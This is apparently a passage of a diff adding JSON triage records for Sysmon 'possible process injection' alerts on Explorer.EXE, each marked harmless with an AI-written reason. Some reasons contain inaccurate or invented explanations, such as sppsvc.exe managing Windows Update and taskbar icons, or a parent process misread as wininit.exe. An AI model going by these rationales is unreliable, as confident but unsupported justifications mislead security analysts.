+    "user": "NT AUTHORITY\\LOCAL SERVICE",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe",
+    "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+    "grandparentCommandLine": "wininit.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    434893
+   ]
+  },
+  "case": 97
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "This is a standard Windows system process (svchost.exe) managing the FontCache service. It is a legitimate, harmless background activity required for Windows to function correctly.",
+  "count": 4,
+  "first": "2020-05-02T03:21:07",
+  "last": "2020-05-02T03:21:07",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:07",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\svchost.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\svchost.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < fntcache.dll < KERNEL32.DLL",
+    "grantedAccess": "0x40",
+    "commandLine": "C:\\windows\\system32\\svchost.exe -k LocalService -p -s FontCache",
+    "user": "NT AUTHORITY\\LOCAL SERVICE",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe",
+    "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+    "grandparentCommandLine": "wininit.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    434909
+   ]
+  },
+  "case": 98
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "svchost.exe is a legitimate system process responsible for hosting Windows services. Accessing Explorer from svchost is a standard, expected behavior for system initialization and service management, not an attack.",
+  "count": 2,
+  "first": "2020-05-02T03:21:07",
+  "last": "2020-05-02T03:21:07",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:07",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\svchost.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\svchost.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < RPCRT4.dll < combase.dll < wpncore.dll",
+    "grantedAccess": "0x1000",
+    "commandLine": "C:\\windows\\system32\\svchost.exe -k UnistackSvcGroup -s WpnUserService",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe",
+    "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+    "grandparentCommandLine": "wininit.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    434960
+   ]
+  },
+  "case": 99
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "This is a standard Windows system event where the System service host (svchost.exe) legitimately accesses the Explorer process to manage services. The command line, user context (SYSTEM), and call trace are all consistent with normal Windows boot and service management operations.",
+  "count": 2,
+  "first": "2020-05-02T03:21:08",
+  "last": "2020-05-02T03:21:27",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:08",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\svchost.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\svchost.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < psmserviceexthost.dll < KERNEL32.DLL",
+    "grantedAccess": "0x2000",
+    "commandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p",
+    "user": "NT AUTHORITY\\SYSTEM",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe",
+    "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+    "grandparentCommandLine": "wininit.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    435266
+   ]
+  },
+  "case": 100
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "This is a standard Windows indexing operation initiated by the SearchIndexer service during system startup. The process is running with SYSTEM privileges as expected for a core system service, accessing Explorer to update the search index. No malicious commands or suspicious user input are present.",
+  "count": 9,
+  "first": "2020-05-02T03:21:08",
+  "last": "2020-05-02T03:21:08",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:08",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\SearchIndexer.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\SearchIndexer.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < SearchIndexer.exe < RPCRT4.dll < combase.dll",
+    "grantedAccess": "0x1000",
+    "commandLine": "C:\\windows\\system32\\SearchIndexer.exe /Embedding",
+    "user": "NT AUTHORITY\\SYSTEM",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe",
+    "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+    "grandparentCommandLine": "wininit.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    435341
+   ]
+  },
+  "case": 101
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "This is a standard Windows service initialization sequence. svchost.exe is a legitimate system process responsible for running network profile services. The call trace shows standard system DLLs and the process was started by wininit.exe during normal boot or service startup.",
+  "count": 4,
+  "first": "2020-05-02T03:21:09",
+  "last": "2020-05-02T03:21:09",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:09",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\System32\\svchost.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\System32\\svchost.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < RPCRT4.dll < combase.dll < netprofmsvc.dll",
+    "grantedAccess": "0x101000",
+    "commandLine": "C:\\windows\\System32\\svchost.exe -k LocalService -p -s netprofm",
+    "user": "NT AUTHORITY\\LOCAL SERVICE",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe",
+    "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+    "grandparentCommandLine": "wininit.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    435842
+   ]
+  },
+  "case": 102
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "RuntimeBroker.exe is a legitimate Windows system component responsible for managing app runtime and background tasks. Its access to Explorer via standard system DLLs and launched by svchost.exe is typical normal behavior, not an attack.",
+  "count": 55,
+  "first": "2020-05-02T03:21:09",
+  "last": "2020-05-02T03:21:09",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:09",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\Windows\\System32\\RuntimeBroker.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\Windows\\System32\\RuntimeBroker.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < SHCORE.dll < windows.storage.dll",
+    "grantedAccess": "0x40",
+    "commandLine": "C:\\Windows\\System32\\RuntimeBroker.exe -Embedding",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\svchost.exe",
+    "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p",
+    "grandparentImage": "C:\\Windows\\System32\\services.exe",
+    "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    435934
+   ]
+  },
+  "case": 103
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "RuntimeBroker.exe is a legitimate Windows system component responsible for managing app runtime environments. Its access to Explorer via standard system DLLs and launched by svchost.exe is normal behavior for legitimate Windows functionality.",
+  "count": 28,
+  "first": "2020-05-02T03:21:09",
+  "last": "2020-05-02T03:21:09",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:09",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\Windows\\System32\\RuntimeBroker.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\Windows\\System32\\RuntimeBroker.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < SHCORE.dll < windows.storage.dll < KERNEL32.DLL",
+    "grantedAccess": "0x40",
+    "commandLine": "C:\\Windows\\System32\\RuntimeBroker.exe -Embedding",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\svchost.exe",
+    "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p",
+    "grandparentImage": "C:\\Windows\\System32\\services.exe",
+    "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    435935
+   ]
+  },
+  "case": 104
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "Windows SmartScreen is a legitimate, built-in security feature designed to prevent phishing and malware. Its execution by the system service host (svchost.exe) is standard, expected behavior for Windows security updates and user protection.",
+  "count": 3,
+  "first": "2020-05-02T03:21:18",
+  "last": "2020-05-02T03:21:18",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:18",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\Windows\\System32\\smartscreen.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\Windows\\System32\\smartscreen.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < RPCRT4.dll < combase.dll < smartscreen.exe",
+    "grantedAccess": "0x1400",
+    "commandLine": "C:\\Windows\\System32\\smartscreen.exe -Embedding",
+    "user": "corp\\user1",
+    "parentImage": "C:\\Windows\\System32\\svchost.exe",
+    "parentCommandLine": "C:\\windows\\system32\\svchost.exe -k DcomLaunch -p",
+    "grandparentImage": "C:\\Windows\\System32\\services.exe",
+    "grandparentCommandLine": "C:\\windows\\system32\\services.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    437022
+   ]
+  },
+  "case": 105
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "This is a standard Windows update mechanism. The Software Protection Platform service (sppsvc.exe) is a legitimate system component responsible for managing Windows Update and servicing. It frequently accesses the Explorer process to handle UI updates and is not indicative of an attack.",
+  "count": 1,
+  "first": "2020-05-02T03:21:20",
+  "last": "2020-05-02T03:21:20",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:20",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\sppsvc.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\sppsvc.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < sppsvc.exe < RPCRT4.dll < KERNEL32.DLL",
+    "grantedAccess": "0x100000",
+    "commandLine": "C:\\windows\\system32\\sppsvc.exe",
+    "user": "NT AUTHORITY\\NETWORK SERVICE",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe",
+    "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+    "grandparentCommandLine": "wininit.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    437502
+   ]
+  },
+  "case": 106
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "This is a standard Windows system event. The Software Protection Platform service (sppsvc.exe) is a legitimate Microsoft component responsible for Windows Update and licensing. It frequently interacts with the Explorer process to update the taskbar and system tray icons. The user context (NETWORK SERVICE) and call trace are consistent with normal Windows operation.",
+  "count": 1,
+  "first": "2020-05-02T03:21:20",
+  "last": "2020-05-02T03:21:20",
+  "computers": [
+   "PC-4"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:20",
+   "computer": "PC-4",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\sppsvc.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\sppsvc.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < sppsvc.exe < RPCRT4.dll < KERNEL32.DLL",
+    "grantedAccess": "0x40",
+    "commandLine": "C:\\windows\\system32\\sppsvc.exe",
+    "user": "NT AUTHORITY\\NETWORK SERVICE",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe",
+    "grandparentImage": "C:\\Windows\\System32\\wininit.exe",
+    "grandparentCommandLine": "wininit.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "SCRANTON",
+    "Microsoft-Windows-Sysmon/Operational",
+    437503
+   ]
+  },
+  "case": 107
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "This is a standard Windows system event where the system service host (svchost.exe) legitimately accesses the Explorer process to manage UI components. The call trace shows standard system libraries (ntdll, KERNELBASE, RPCRT4) used for normal RPC communication, not malicious injection.",
+  "count": 168,
+  "first": "2020-05-02T03:21:57",
+  "last": "2020-05-02T03:22:01",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:21:57",
+   "computer": "PC-2",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\svchost.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\svchost.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < lsm.dll < RPCRT4.dll < KERNEL32.DLL",
+    "grantedAccess": "0x1000"
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    356081
+   ]
+  },
+  "case": 108
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "This is a standard Windows update mechanism. The Software Protection Platform service (sppsvc.exe) is a legitimate system component responsible for managing Windows Update and servicing. It frequently accesses the Explorer process to handle update notifications and UI interactions. The 'NETWORK SERVICE' user is the correct account for this background service.",
+  "count": 1,
+  "first": "2020-05-02T03:22:01",
+  "last": "2020-05-02T03:22:01",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:22:01",
+   "computer": "PC-2",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\sppsvc.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\sppsvc.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < sppsvc.exe < RPCRT4.dll < KERNEL32.DLL",
+    "grantedAccess": "0x100000",
+    "commandLine": "C:\\windows\\system32\\sppsvc.exe",
+    "user": "NT AUTHORITY\\NETWORK SERVICE",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    356437
+   ]
+  },
+  "case": 109
+ },
+ {
+  "status": "closed",
+  "why": "The AI says harmless and the safety check agrees",
+  "verdict": "harmless",
+  "reason": "This is a standard Windows update mechanism. The Software Protection Platform service (sppsvc.exe) is a legitimate system component responsible for managing Windows Update and servicing. It frequently accesses the Explorer process to handle UI updates and is not indicative of an attack.",
+  "count": 1,
+  "first": "2020-05-02T03:22:01",
+  "last": "2020-05-02T03:22:01",
+  "computers": [
+   "PC-2"
+  ],
+  "alarm": {
+   "time": "2020-05-02T03:22:01",
+   "computer": "PC-2",
+   "windows_event": 10,
+   "level": 12,
+   "rule": 92910,
+   "title": "Explorer process was accessed by C:\\windows\\system32\\sppsvc.exe, possible process injection",
+   "fields": {
+    "sourceImage": "C:\\windows\\system32\\sppsvc.exe",
+    "targetImage": "C:\\windows\\Explorer.EXE",
+    "callTrace": "ntdll.dll < KERNELBASE.dll < sppsvc.exe < RPCRT4.dll < KERNEL32.DLL",
+    "grantedAccess": "0x40",
+    "commandLine": "C:\\windows\\system32\\sppsvc.exe",
+    "user": "NT AUTHORITY\\NETWORK SERVICE",
+    "parentImage": "C:\\Windows\\System32\\services.exe",
+    "parentCommandLine": "C:\\windows\\system32\\services.exe"
+   },
+   "too_long": [],
+   "evidence": [
+    "NASHUA",
+    "Microsoft-Windows-Sysmon/Operational",
+    356438
+   ]
+  },
+  "case": 110
+ }
+]
